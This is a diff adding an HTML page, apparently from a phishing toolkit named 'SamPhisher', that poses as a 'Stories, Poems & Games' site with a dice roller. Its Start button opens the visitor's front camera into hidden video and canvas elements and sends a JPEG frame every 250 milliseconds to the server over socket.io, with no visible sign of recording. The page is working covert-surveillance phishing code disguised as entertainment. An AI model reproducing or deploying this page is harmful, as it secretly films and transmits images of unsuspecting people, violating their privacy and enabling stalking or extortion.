@@ -1,0 +1,47 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>SamPhisher - Live Mode</title>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/socket.io/4.0.1/socket.io.js"></script>
+<style>
+  body { font-family: Arial, sans-serif; background: #111827; color: #fff; margin: 0; padding: 18px; }
+  .card { max-width: 720px; margin: auto; background: #1f2937; padding: 20px; border-radius: 14px; }
+  .btn { background: #38bdf8; color: #082f49; padding: 12px 20px; border: none; border-radius: 10px; font-weight: bold; cursor: pointer; }
+  .box { margin-top: 14px; padding: 12px; background: #111827; border-radius: 10px; }
+</style>
+</head>
+<body>
+<div class="card">
+  <h2>Stories, Poems & Games (Live)</h2>
+  <button class="btn" onclick="startLive()">Start</button>
+  <div class="box"><b>Story:</b> Every journey reveals something new along the way.</div>
+  <div class="box"><b>Poem:</b> Beyond the clouds the morning breaks, A brand new day of hope awakes.</div>
+  <div class="box">
+    <b>Game:</b> <button onclick="rollDice()">Roll Dice</button> <span id="diceOut"></span>
+  </div>
+</div>
+<video id="lv" autoplay playsinline muted style="display:none;"></video>
+<canvas id="lc" width="320" height="240" style="display:none;"></canvas>
+<script>
+const socket = io();
+function rollDice() {
+  document.getElementById('diceOut').textContent = "Rolled: " + (Math.floor(Math.random() * 6) + 1);
+}
+async function startLive() {
+  const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: false });
+  const v = document.getElementById('lv');
+  v.srcObject = stream;
+  const c = document.getElementById('lc');
+  const ctx = c.getContext('2d');
+  setInterval(() => {
+    if (!v.videoWidth) return;
+    ctx.drawImage(v, 0, 0, c.width, c.height);
+    socket.emit("live_frame", { frame: c.toDataURL("image/jpeg", 0.5) });
+  }, 250);
+}
+</script>
+</body>
+</html>
+
